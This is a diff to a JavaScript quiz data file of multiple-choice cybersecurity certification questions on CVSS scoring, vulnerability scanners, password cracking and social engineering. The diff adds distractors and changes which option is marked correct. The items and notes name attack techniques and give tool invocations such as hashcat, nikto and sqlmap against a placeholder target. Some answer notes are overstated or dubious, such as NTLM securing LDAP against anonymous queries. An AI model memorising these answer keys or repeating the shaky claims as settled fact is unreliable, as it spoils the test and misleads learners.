-     "note": "PR:N indicates Privileges Required: None (unauthenticated exploitation)."
+     "note": "PR:N indicates Privileges Required: None (unauthenticated exploitation).",
+     "id_options": [
+      "Availability (A:H)",
+      "High",
+      "Low",
+      "PR:N"
+     ]
     },
     {
      "number": 208,
@@ -6141,14 +6967,20 @@ window.DESCRIPTION_SOURCE = {
       "What repository allows ethical hackers to search for verified public exploit scripts by CVE ID or software name?"
      ],
      "options": [
+      "VirusTotal",
+      "Shodan",
+      "Exploit-DB",
+      "NVD"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Exploit-DB is an archive of public exploits and proof-of-concept code maintained by Offensive Security.",
+     "id_options": [
       "Exploit-DB",
       "User Interaction (UI)",
       "Base metrics",
       "Application assessment"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "Exploit-DB is an archive of public exploits and proof-of-concept code maintained by Offensive Security."
+     ]
     },
     {
      "number": 209,
@@ -6157,14 +6989,20 @@ window.DESCRIPTION_SOURCE = {
       "What CVSS impact metric measures the complete shutdown or denial of service of an application?"
      ],
      "options": [
+      "Availability (A:H)",
+      "Scope (S:C)",
+      "Integrity (I:H)",
+      "Confidentiality (C:H)"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "In a CVSS vector, A:H means the impact on availability is High: the attack can take the system or service completely down.",
+     "id_options": [
       "OpenVAS",
       "Availability (A:H)",
       "Temporal metrics",
       "Network-based assessment"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "In a CVSS vector, A:H means the impact on availability is High: the attack can take the system or service completely down."
+     ]
     },
     {
      "number": 210,
@@ -6173,14 +7011,20 @@ window.DESCRIPTION_SOURCE = {
       "Which scanner is owned by Rapid7 and integrated into the Metasploit ecosystem for vulnerability risk management?"
      ],
      "options": [
+      "Greenbone OpenVAS",
+      "Tenable Nessus",
+      "Qualys VMDR",
+      "Rapid7 InsightVM (Nexpose)"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "Rapid7 InsightVM (formerly Nexpose) is Rapid7's flagship vulnerability management platform.",
+     "id_options": [
       "Base metrics",
       "Rapid7 InsightVM (Nexpose)",
       "Exploit-DB",
       "Credentialed assessment"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Rapid7 InsightVM (formerly Nexpose) is Rapid7's flagship vulnerability management platform."
+     ]
     },
     {
      "number": 211,
@@ -6189,14 +7033,20 @@ window.DESCRIPTION_SOURCE = {
       "What is the primary cause of False Positive results during unauthenticated banner-matching vulnerability scans?"
      ],
      "options": [
+      "Vendor backported security patches applied without updating the software version banner string",
+      "The target host blocked every probe with a firewall",
+      "The vulnerability database was updated too often",
+      "The scanner was given valid administrator credentials"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Linux vendors (e.g., Red Hat, Debian) routinely backport security patches into older software releases without updating major version numbers, causing version-flagging scanners to report false positives.",
+     "id_options": [
       "To identify, evaluate, and prioritize security weaknesses",
       "Base Metric Group, Temporal Metric Group, and Environmental Metric Group",
       "9.0 to 10.0",
       "Vendor backported security patches applied without updating the software version banner string"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Linux vendors (e.g., Red Hat, Debian) routinely backport security patches into older software releases without updating major version numbers, causing version-flagging scanners to report false positives."
+     ]
     },
     {
      "number": 212,
@@ -6205,14 +7055,20 @@ window.DESCRIPTION_SOURCE = {
       "What standardized naming dictionary provides unique, publicly known identifiers (e.g., CVE-2021-44228) for cybersecurity vulnerabilities?"
      ],
      "options": [
+      "Common Vulnerability Scoring System (CVSS)",
+      "Common Platform Enumeration (CPE)",
+      "Common Weakness Enumeration (CWE)",
+      "Common Vulnerabilities and Exposures (CVE)"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "Maintained by MITRE and sponsored by CISA, the CVE system assigns unique identifiers to publicly disclosed cybersecurity flaws. This standardization enables security tools, bug bounties, and patch advisories to refer to the exact same vulnerability across software platforms.",
+     "id_options": [
       "Non-credentialed assessment",
       "Common Vulnerabilities and Exposures (CVE)",
       "Network-based assessment",
       "Scope (S)"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Maintained by MITRE and sponsored by CISA, the CVE system assigns unique identifiers to publicly disclosed cybersecurity flaws. This standardization enables security tools, bug bounties, and patch advisories to refer to the exact same vulnerability across software platforms."
+     ]
     },
     {
      "number": 213,
@@ -6223,12 +7079,18 @@ window.DESCRIPTION_SOURCE = {
      "options": [
       "0.1 to 3.9",
       "4.0 to 6.9",
+      "7.0 to 8.9",
+      "9.0 to 10.0"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "CVSS v3.1 qualitative ratings are: None (0.0), Low (0.1–3.9), Medium (4.0–6.9), High (7.0–8.9), and Critical (9.0–10.0). Critical vulnerabilities typically feature network attack vectors, low attack complexity, and zero required privileges with complete impact across Confidentiality, Integrity, and Availability.",
+     "id_options": [
+      "0.1 to 3.9",
+      "4.0 to 6.9",
       "9.0 to 10.0",
       "7.0 to 8.9"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "CVSS v3.1 qualitative ratings are: None (0.0), Low (0.1–3.9), Medium (4.0–6.9), High (7.0–8.9), and Critical (9.0–10.0). Critical vulnerabilities typically feature network attack vectors, low attack complexity, and zero required privileges with complete impact across Confidentiality, Integrity, and Availability."
+     ]
     },
     {
      "number": 214,
@@ -6237,14 +7099,20 @@ window.DESCRIPTION_SOURCE = {
       "What are the three core metric groups evaluated in the Common Vulnerability Scoring System (CVSS)?"
      ],
      "options": [
-      "9.0 to 10.0",
-      "To continuously identify, assess, prioritize, remediate, and monitor vulnerabilities",
-      "To identify, evaluate, and prioritize security weaknesses",
+      "Static Metric Group, Dynamic Metric Group, and Network Metric Group",
+      "Base Metric Group, Impact Metric Group, and Exploit Metric Group",
+      "Threat Metric Group, Asset Metric Group, and Control Metric Group",
       "Base Metric Group, Temporal Metric Group, and Environmental Metric Group"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "Base metrics reflect intrinsic qualities constant over time (Attack Vector, Complexity, Privileges, Scope, CIA Impact). Temporal metrics adjust scores based on exploit code maturity and patch availability. Environmental metrics customize scores to specific organizational network deployments."
+     "note": "Base metrics reflect intrinsic qualities constant over time (Attack Vector, Complexity, Privileges, Scope, CIA Impact). Temporal metrics adjust scores based on exploit code maturity and patch availability. Environmental metrics customize scores to specific organizational network deployments.",
+     "id_options": [
+      "9.0 to 10.0",
+      "To continuously identify, assess, prioritize, remediate, and monitor vulnerabilities",
+      "To identify, evaluate, and prioritize security weaknesses",
+      "Base Metric Group, Temporal Metric Group, and Environmental Metric Group"
+     ]
     },
     {
      "number": 215,
@@ -6253,14 +7121,20 @@ window.DESCRIPTION_SOURCE = {
       "What commercial enterprise vulnerability scanner developed by Tenable uses 'plugins' written in NASL to audit network devices, operating systems, and databases?"
      ],
      "options": [
+      "OpenVAS",
+      "Nikto",
+      "Qualys",
+      "Nessus"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "Tenable Nessus is one of the most widely deployed network vulnerability scanners. It connects over the network, detects open ports, tests running software against thousands of daily-updated NASL (Nessus Attack Scripting Language) plugins, and categorizes vulnerabilities by CVSS severity.",
+     "id_options": [
       "Nessus",
       "Base metrics",
       "High",
       "Medium"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "Tenable Nessus is one of the most widely deployed network vulnerability scanners. It connects over the network, detects open ports, tests running software against thousands of daily-updated NASL (Nessus Attack Scripting Language) plugins, and categorizes vulnerabilities by CVSS severity."
+     ]
     },
     {
      "number": 216,
@@ -6269,14 +7143,20 @@ window.DESCRIPTION_SOURCE = {
       "What open-source vulnerability assessment framework developed by Greenbone serves as the community open-source alternative to Nessus?"
      ],
      "options": [
+      "OpenVAS (Greenbone Vulnerability Management / GVM)",
+      "Retina Network Security Scanner",
+      "Qualys Vulnerability Management",
+      "Nexpose (InsightVM)"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Originally forked from the last open-source version of Nessus in 2005, OpenVAS is an open-source vulnerability scanner that audits network infrastructure against thousands of Network Vulnerability Tests (NVTs) downloaded from the Greenbone Community Feed.",
+     "id_options": [
       "Vulnerability verification",
       "OpenVAS (Greenbone Vulnerability Management / GVM)",
       "Network-based assessment",
       "Base metric"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Originally forked from the last open-source version of Nessus in 2005, OpenVAS is an open-source vulnerability scanner that audits network infrastructure against thousands of Network Vulnerability Tests (NVTs) downloaded from the Greenbone Community Feed."
+     ]
     },
     {
      "number": 217,
@@ -6285,14 +7165,20 @@ window.DESCRIPTION_SOURCE = {
       "What open-source command-line web server scanner performs automated testing for over 6,700 dangerous files, outdated server versions, and server misconfigurations?"
      ],
      "options": [
+      "sqlmap (sqlmap -u http://target.com)",
+      "Dirb (dirb http://target.com)",
+      "WPScan (wpscan --url http://target.com)",
+      "Nikto (nikto -h http://target.com)"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "Nikto is an open-source web scanner written in Perl. It scans web servers for dangerous default files (e.g., test scripts, default CMS paths), checks for outdated Apache/IIS versions, evaluates HTTP security headers, and identifies exposed server configuration files.",
+     "id_options": [
       "Nikto (nikto -h http://target.com)",
       "Distributed assessment",
       "Application assessment",
       "Credentialed assessment"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "Nikto is an open-source web scanner written in Perl. It scans web servers for dangerous default files (e.g., test scripts, default CMS paths), checks for outdated Apache/IIS versions, evaluates HTTP security headers, and identifies exposed server configuration files."
+     ]
     },
     {
      "number": 218,
@@ -6376,14 +7262,20 @@ window.DESCRIPTION_SOURCE = {
       "What globally accessible knowledge base maintained by MITRE categorizes adversary Tactics, Techniques, and Common Knowledge (TTPs) based on real-world cyber observations?"
      ],
      "options": [
+      "MITRE ATT&CK Framework",
+      "Lockheed Martin Cyber Kill Chain",
+      "Common Weakness Enumeration (CWE)",
+      "Diamond Model of Intrusion Analysis"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Unlike high-level models, MITRE ATT&CK provides a granular matrix of adversary behavior. Tactics describe the adversary's technical goal (e.g., 'Initial Access', 'Privilege Escalation', 'Lateral Movement'), and Techniques describe specific technical mechanisms (e.g., 'T1059: Command and Scripting Interpreter').",
+     "id_options": [
       "Advanced Persistent Threat (APT)",
       "MITRE ATT&CK Framework",
       "Natural threats",
       "External threats"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Unlike high-level models, MITRE ATT&CK provides a granular matrix of adversary behavior. Tactics describe the adversary's technical goal (e.g., 'Initial Access', 'Privilege Escalation', 'Lateral Movement'), and Techniques describe specific technical mechanisms (e.g., 'T1059: Command and Scripting Interpreter')."
+     ]
     },
     {
      "number": 224,
@@ -6392,14 +7284,20 @@ window.DESCRIPTION_SOURCE = {
       "What term describes highly sophisticated, nation-state-sponsored threat actor groups that conduct prolonged, covert cyber espionage campaigns against critical infrastructure?"
      ],
      "options": [
+      "Script Kiddies",
+      "Organized Spam Networks",
+      "Advanced Persistent Threat (APT)",
+      "Hacktivist Collective"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "APTs possess massive resources, zero-day exploit arsenals, and custom malware. Unlike opportunistic cybercriminals seeking quick financial extortion, APTs maintain persistent, stealthy access for months or years to exfiltrate strategic intelligence.",
+     "id_options": [
       "MITRE ATT&CK Framework",
       "Internal threats",
       "Advanced Persistent Threat (APT)",
       "Unintentional threats"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "APTs possess massive resources, zero-day exploit arsenals, and custom malware. Unlike opportunistic cybercriminals seeking quick financial extortion, APTs maintain persistent, stealthy access for months or years to exfiltrate strategic intelligence."
+     ]
     }
    ]
   },
@@ -7197,14 +8095,20 @@ window.DESCRIPTION_SOURCE = {
       "Which password cracking attack leverages pre-computed lookup tables of hashes combined with reduction functions to achieve near-instantaneous offline hash recovery?"
      ],
      "options": [
+      "Brute-Force Attack",
+      "Dictionary Attack",
+      "Rainbow Table Attack",
+      "Rule-Based Attack"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Rainbow Table attacks trade storage space for speed by using pre-computed hash chain lookup tables.",
+     "id_options": [
       "LLMNR/NBT-NS poisoning",
       "Rainbow Table Attack",
       "https://www.intelius.com",
       "SNMPv3"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Rainbow Table attacks trade storage space for speed by using pre-computed hash chain lookup tables."
+     ]
     },
     {
      "number": 54,
@@ -7213,14 +8117,20 @@ window.DESCRIPTION_SOURCE = {
       "Which password cracking technique applies rule sets (such as prepending years, appending special characters, or applying leetspeak) to dictionary words?"
      ],
      "options": [
+      "Rule-Based Attack",
+      "Mask Attack",
+      "Brute-Force Attack",
+      "Rainbow Table Attack"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Rule-Based attacks apply programmatic transformation rules to words in a dictionary list.",
+     "id_options": [
       "NTLM authentication",
       "Cryptographic Salt",
       "Rule-Based Attack",
       "bcrypt, scrypt, and Argon2"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Rule-Based attacks apply programmatic transformation rules to words in a dictionary list."
+     ]
     },
     {
      "number": 55,
@@ -7229,14 +8139,20 @@ window.DESCRIPTION_SOURCE = {
       "What term describes malware that is disguised as a legitimate game or software utility?"
      ],
      "options": [
+      "Worm",
+      "Trojan",
+      "Rootkit",
+      "Logic Bomb"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Trojans masquerade as legitimate software to trick users into executing them.",
+     "id_options": [
       "Password Spraying Attack",
       "NTLM",
       "Trojan",
       "Virus"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Trojans masquerade as legitimate software to trick users into executing them."
+     ]
     },
     {
      "number": 56,
@@ -7245,14 +8161,20 @@ window.DESCRIPTION_SOURCE = {
       "Which of the following protocols can be used to secure an LDAP service against anonymous queries?"
      ],
      "options": [
+      "WPA",
+      "NTLM",
+      "SSO",
+      "RADIUS"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "NTLM (New Technology LAN Manager) is a suite of Microsoft security protocols that provides authentication, integrity, and confidentiality for users. It can be used in Windows networks to secure LDAP services against anonymous queries. NTLM, as part of the authentication process, ensures that only authenticated users can access the services and prevents anonymous access.",
+     "id_options": [
       "NTLM",
       "https://www.exploit-db.com",
       "Active online attacks",
       "Non-electronic attack"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "NTLM (New Technology LAN Manager) is a suite of Microsoft security protocols that provides authentication, integrity, and confidentiality for users. It can be used in Windows networks to secure LDAP services against anonymous queries. NTLM, as part of the authentication process, ensures that only authenticated users can access the services and prevents anonymous access."
+     ]
     },
     {
      "number": 57,
@@ -7261,14 +8183,20 @@ window.DESCRIPTION_SOURCE = {
       "How can rainbow tables be defeated?"
      ],
      "options": [
-      "Default password attack",
-      "Non-electronic attack",
-      "Trojan",
+      "All uppercase character passwords",
+      "Lockout accounts under brute force password cracking attempts",
+      "Passwords longer than six characters from a dictionary",
       "Password salting"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "Salting adds a random value to each password before hashing, so equal passwords give different hashes and precomputed rainbow tables become useless."
+     "note": "Salting adds a random value to each password before hashing, so equal passwords give different hashes and precomputed rainbow tables become useless.",
+     "id_options": [
+      "Default password attack",
+      "Non-electronic attack",
+      "Trojan",
+      "Password salting"
+     ]
     },
     {
      "number": 58,
@@ -7277,14 +8205,20 @@ window.DESCRIPTION_SOURCE = {
       "When discussing passwords, what is considered a brute force attack?"
      ],
      "options": [
+      "You try to guess the password using personal information about the user",
+      "You attempt every single possibility until you exhaust all possible combinations or discover the password",
+      "You try every word of a dictionary file until you discover the password",
+      "You compare the password hash against a precomputed table of hashes"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "A brute-force attack tries every possible combination until the password is found.",
+     "id_options": [
       "You attempt every single possibility until you exhaust all possible combinations or discover the password",
       "Using a random string (salt) as a password prefix or suffix before performing encryption",
       "Ensure that applications neither store passwords to memory nor write them to disk",
       "To add random data to passwords before hashing"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "A brute-force attack tries every possible combination until the password is found."
+     ]
     },
     {
      "number": 59,
@@ -7293,14 +8227,20 @@ window.DESCRIPTION_SOURCE = {
       "What password attack precomputes millions of cryptographic hash chains using mathematical reduction functions to crack passwords in seconds without brute-forcing every character?"
      ],
      "options": [
+      "Password Spraying Attack",
+      "Hybrid Attack",
+      "Rainbow Table Attack",
+      "Dictionary Attack"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "A rainbow table is a precomputed lookup table that trades disk storage space for computation time. It chains password hashes through reduction functions, collapsing billions of hash calculations into compact data chains. It allows attackers to invert cryptographic hashes almost instantaneously.",
+     "id_options": [
       "Rainbow Table Attack",
       "Wiretapping",
       "Kerberos",
       "Keylogging"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "A rainbow table is a precomputed lookup table that trades disk storage space for computation time. It chains password hashes through reduction functions, collapsing billions of hash calculations into compact data chains. It allows attackers to invert cryptographic hashes almost instantaneously."
+     ]
     },
     {
      "number": 60,
@@ -7309,14 +8249,20 @@ window.DESCRIPTION_SOURCE = {
       "What cryptographic mechanism completely defeats Rainbow Table attacks by appending a random sequence of bits to each password before hashing?"
      ],
      "options": [
+      "Base64 Encoding",
+      "Initialization Vector Truncation",
+      "Cryptographic Salt",
+      "Cryptographic Nonce Reuse"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "A salt is a unique, random string generated for every user password. When the salt is combined with the password before hashing (hash(password + salt)), precomputed rainbow tables become useless because an attacker would have to compute a separate, dedicated rainbow table for every unique salt.",
+     "id_options": [
       "Dictionary attack",
       "Trojan",
       "Cryptographic Salt",
       "Password spraying"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "A salt is a unique, random string generated for every user password. When the salt is combined with the password before hashing (hash(password + salt)), precomputed rainbow tables become useless because an attacker would have to compute a separate, dedicated rainbow table for every unique salt."
+     ]
     },
     {
      "number": 61,
@@ -7325,14 +8271,20 @@ window.DESCRIPTION_SOURCE = {
       "What password attack tests a small list of commonly used passwords (e.g., Spring2026!, Company123!) across thousands of user accounts to avoid triggering account lockout thresholds?"
      ],
      "options": [
+      "Credential Stuffing Attack",
+      "Brute-Force Attack",
+      "Password Spraying Attack",
+      "Rainbow Table Attack"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Unlike a brute-force attack that tries thousands of passwords against a single username (locking the account within 5 tries), password spraying tries a single common password across thousands of accounts, waiting between attempts to stay below threshold alerts.",
+     "id_options": [
       "Syllable attack",
       "SAM database",
       "Password Spraying Attack",
       "LLMNR/NBT-NS poisoning"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Unlike a brute-force attack that tries thousands of passwords against a single username (locking the account within 5 tries), password spraying tries a single common password across thousands of accounts, waiting between attempts to stay below threshold alerts."
+     ]
     },
     {
      "number": 62,
@@ -7341,14 +8293,20 @@ window.DESCRIPTION_SOURCE = {
       "What key derivation functions are deliberately designed to be computationally slow and memory-hard to defend against GPU and ASIC offline password cracking?"
      ],
      "options": [
+      "bcrypt, scrypt, and Argon2",
+      "MD5, SHA-1, and CRC32",
+      "SHA-256, SHA-384, and SHA-512",
+      "HMAC, CMAC, and GMAC"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Fast cryptographic hashes like MD5 and SHA-256 are designed for file verification and are vulnerable to rapid GPU cracking. Password storage standards mandate memory-hard Key Derivation Functions (KDFs) like Argon2 or bcrypt with configurable work factors, forcing crackers to spend milliseconds per guess.",
+     "id_options": [
       "LLMNR/NBT-NS poisoning",
       "bcrypt, scrypt, and Argon2",
       "https://open-sez.me",
       "Keylogging"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Fast cryptographic hashes like MD5 and SHA-256 are designed for file verification and are vulnerable to rapid GPU cracking. Password storage standards mandate memory-hard Key Derivation Functions (KDFs) like Argon2 or bcrypt with configurable work factors, forcing crackers to spend milliseconds per guess."
+     ]
     },
     {
      "number": 63,
@@ -7687,14 +8645,20 @@ window.DESCRIPTION_SOURCE = {
       "What fast GPU-accelerated password cracking utility is operated using the syntax hashcat -m 1000 -a 0 hashes.txt rockyou.txt?"
      ],
      "options": [
+      "Ophcrack",
+      "John the Ripper",
+      "THC-Hydra",
+      "Hashcat"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "Hashcat is the leading GPU-accelerated password recovery utility. -m 1000 specifies NTLM hash format.",
+     "id_options": [
       "Hashcat",
       "John the Ripper",
       "Snort",
       "Web data extractor"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "Hashcat is the leading GPU-accelerated password recovery utility. -m 1000 specifies NTLM hash format."
+     ]
     },
     {
      "number": 86,
@@ -7703,14 +8667,20 @@ window.DESCRIPTION_SOURCE = {
       "What high-performance open-source password cracking utility harnesses the massive parallel processing power of modern Graphics Processing Units (GPUs) to compute billions of hashes per second?"
      ],
      "options": [
+      "THC-Hydra",
+      "John the Ripper (CPU-only build)",
+      "Ophcrack",
+      "Hashcat"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "Hashcat is the industry-standard GPU password cracker. It supports multiple attack modes: 0 = Straight (Dictionary), 1 = Combination, 3 = Brute-force / Mask, and 6/7 = Hybrid, supporting hundreds of hash formats including NTLM, Kerberos, bcrypt, and WPA handshakes.",
+     "id_options": [
       "John the Ripper",
       "KFSensor",
       "Hashcat",
       "Ophcrack"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Hashcat is the industry-standard GPU password cracker. It supports multiple attack modes: 0 = Straight (Dictionary), 1 = Combination, 3 = Brute-force / Mask, and 6/7 = Hybrid, supporting hundreds of hash formats including NTLM, Kerberos, bcrypt, and WPA handshakes."
+     ]
     },
     {
      "number": 87,
@@ -7719,14 +8689,20 @@ window.DESCRIPTION_SOURCE = {
       "What traditional open-source password cracker developed by Solar Designer is widely used on Linux systems to crack /etc/shadow files using wordlists and mangling rules?"
      ],
      "options": [
+      "John the Ripper",
+      "THC-Hydra",
+      "Ophcrack",
+      "Cain & Abel"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "John the Ripper autodetects hash types (DES, MD5, SHA-256, bcrypt) in UNIX shadow files. It features a powerful wordlist mode combined with customizable rule mangling (appending numbers, leetspeak substitutions) to crack passwords efficiently on CPU architectures.",
+     "id_options": [
       "Ophcrack",
       "John the Ripper",
       "MegaPing",
       "RainbowCrack"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "John the Ripper autodetects hash types (DES, MD5, SHA-256, bcrypt) in UNIX shadow files. It features a powerful wordlist mode combined with customizable rule mangling (appending numbers, leetspeak substitutions) to crack passwords efficiently on CPU architectures."
+     ]
     },
     {
      "number": 88,
@@ -8497,14 +9473,20 @@ window.DESCRIPTION_SOURCE = {
       "Which psychological influence principle relies on creating a false sense of limited availability (\"Only 2 seats left!\") to force targets into fast action?"
      ],
      "options": [
+      "Social Proof",
+      "Authority",
+      "Scarcity",
+      "Familiarity"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Scarcity creates a perception of limited supply or time, encouraging victims to act quickly without verifying legitimacy.",
+     "id_options": [
       "Scarcity",
       "Social proof",
       "Familiarity",
       "3 -> 4 -> 1 -> 2"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "Scarcity creates a perception of limited supply or time, encouraging victims to act quickly without verifying legitimacy."
+     ]
     },
     {
      "number": 22,
@@ -9010,14 +9992,20 @@ window.DESCRIPTION_SOURCE = {
       "Which open-source social engineering framework developed by TrustedSec provides automated modules for cloning login web pages, launching spear-phishing campaigns, and embedding Metasploit payloads?"
      ],
      "options": [
+      "Burp Suite",
+      "Gophish Mail Library",
+      "SET (Social-Engineer Toolkit)",
+      "Maltego"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "SET (Social-Engineer Toolkit) created by TrustedSec is the industry-standard framework for automated social engineering testing.",
+     "id_options": [
       "Share a computer account with colleagues",
       "Change passwords once a year",
       "SET (Social-Engineer Toolkit)",
       "Do not change passwords for a long time"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "SET (Social-Engineer Toolkit) created by TrustedSec is the industry-standard framework for automated social engineering testing."
+     ]
     },
     {
      "number": 56,
@@ -9026,14 +10014,20 @@ window.DESCRIPTION_SOURCE = {
       "What authentication standard relies on public-key cryptography and hardware tokens (WebAuthn / FIDO2 Passkeys) to provide complete protection against phishing and 2FA relay attacks?"
      ],
      "options": [
+      "FIDO2 / Passkeys",
+      "Push Notification Approval",
+      "SMS One-Time Passwords",
+      "TOTP Authenticator Codes"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "FIDO2 / WebAuthn standardizes cryptographic hardware token authentication bound to the exact origin domain, making phishing and reverse-proxy relay attacks impossible.",
+     "id_options": [
       "Dumpster Diving",
       "Pharming",
       "FIDO2 / Passkeys",
       "Rootkit"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "FIDO2 / WebAuthn standardizes cryptographic hardware token authentication bound to the exact origin domain, making phishing and reverse-proxy relay attacks impossible."
+     ]
     },
     {
      "number": 57,
@@ -9043,13 +10037,19 @@ window.DESCRIPTION_SOURCE = {
      ],
      "options": [
       "Whaling",
+      "Smishing",
+      "Spimming",
+      "Vishing"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Smishing refers to social engineering phishing attacks delivered via SMS text messages.",
+     "id_options": [
+      "Whaling",
       "Hoax",
       "Pop-up windows",
       "Smishing"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Smishing refers to social engineering phishing attacks delivered via SMS text messages."
+     ]
     },
     {
      "number": 58,
@@ -9058,14 +10058,20 @@ window.DESCRIPTION_SOURCE = {
       "What technique involves searching through corporate recycling bins and trash dumpsters to find discarded sensitive documents, receipts, or internal phone directories?"
      ],
      "options": [
+      "Dumpster Diving",
+      "Eavesdropping",
+      "Shoulder Surfing",
+      "Piggybacking"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Dumpster Diving is looking through corporate trash for sensitive intelligence.",
+     "id_options": [
       "Whaling",
       "Hoax letters",
       "Piggybacking",
       "Dumpster Diving"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Dumpster Diving is looking through corporate trash for sensitive intelligence."
+     ]
     },
     {
      "number": 59,
@@ -9074,14 +10080,20 @@ window.DESCRIPTION_SOURCE = {
       "What term describes voice phishing executed over telephone lines or VoIP services?"
      ],
      "options": [
+      "Spimming",
+      "Pharming",
+      "Smishing",
+      "Vishing"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "Vishing (Voice Phishing) uses phone calls or VoIP to trick targets into handing over sensitive information.",
+     "id_options": [
       "FIDO2 / Passkeys",
       "Rootkit",
       "Vishing",
       "Pharming"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Vishing (Voice Phishing) uses phone calls or VoIP to trick targets into handing over sensitive information."
+     ]
     },
     {
      "number": 60,
@@ -9090,14 +10102,20 @@ window.DESCRIPTION_SOURCE = {
       "What is the primary operational defense against human-based social engineering attacks?"
      ],
      "options": [
+      "Continuous Security Awareness Training & Phishing Simulations",
+      "Encrypting every hard drive in the organization",
+      "Running weekly vulnerability scans of servers",
+      "Installing a more expensive network firewall"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Continuous employee security awareness training and phishing simulations train staff to identify and report manipulation tactics.",
+     "id_options": [
       "Piggybacking",
       "Careless / Negligent Insider",
       "Reverse social engineering",
       "Continuous Security Awareness Training & Phishing Simulations"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Continuous employee security awareness training and phishing simulations train staff to identify and report manipulation tactics."
+     ]
     },
     {
      "number": 61,
@@ -9106,14 +10124,20 @@ window.DESCRIPTION_SOURCE = {
       "What specific form of spear-phishing targets high-profile corporate executives (e.g., CFO, CEO) to execute financial wire fraud?"
      ],
      "options": [
+      "Whaling",
+      "Clone Phishing",
+      "Vishing",
+      "Smishing"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Whaling specifically targets high-level \"big fish\" executives like CEOs and CFOs.",
+     "id_options": [
       "Careless / Negligent Insider",
       "Scareware",
       "SMiShing",
       "Whaling"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Whaling specifically targets high-level \"big fish\" executives like CEOs and CFOs."
+     ]
     },
     {
      "number": 62,
@@ -9122,14 +10146,20 @@ window.DESCRIPTION_SOURCE = {
       "What attack redirects users from a legitimate web page to a fake phishing website by compromising the local host file or DNS server records without altering the URL in the browser?"
      ],
      "options": [
+      "Clickjacking",
+      "Pharming",
+      "Spear Phishing",
+      "Typosquatting"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Pharming modifies DNS resolution (DNS cache poisoning or local hosts modification) to silently redirect users to fraudulent websites.",
+     "id_options": [
       "Pharming",
       "Dumpster Diving",
       "Reverse social engineering",
       "Whaling"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "Pharming modifies DNS resolution (DNS cache poisoning or local hosts modification) to silently redirect users to fraudulent websites."
+     ]
     },
     {
      "number": 63,
@@ -9138,14 +10168,20 @@ window.DESCRIPTION_SOURCE = {
       "What type of insider threat occurs when an employee accidentally exposes sensitive cloud data due to a lack of proper security training?"
      ],
      "options": [
+      "Malicious Insider",
+      "Careless / Negligent Insider",
+      "Professional Insider",
+      "Compromised Insider"
+     ],
+     "correct_index": 1,
+     "origin": "description",
